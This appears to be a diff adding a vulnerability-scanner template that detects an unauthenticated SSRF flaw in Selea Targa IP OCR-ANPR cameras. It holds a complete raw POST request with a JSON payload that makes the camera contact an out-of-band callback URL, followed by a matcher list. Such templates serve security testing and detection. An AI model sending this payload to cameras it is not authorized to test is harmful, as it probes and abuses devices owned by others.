@@ -1,0 +1,33 @@
+id: targa-camera-ssrf
+info:
+  name: Selea Targa IP OCR-ANPR Camera - Unauthenticated SSRF
+  severity: high
+  tags:
+  - targa
+  - ssrf
+  - oast
+  - iot
+  - camera
+  - selea
+  - vuln
+requests:
+- raw:
+  - 'POST /cps/test_backup_server?ACTION=TEST_IP&NOCONTINUE=TRUE HTTP/1.1
+
+    Host: {{Hostname}}
+
+    content-type: application/json
+
+    Accept: */*
+
+
+    {"test_type":"ip","test_debug":false,"ipnotify_type":"http/get","ipnotify_address":"http://{{interactsh-url}}","ipnotify_username":"","ipnotify_password":"","ipnotify_port":"0","ipnotify_content_type":"","ipnotify_template":""}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
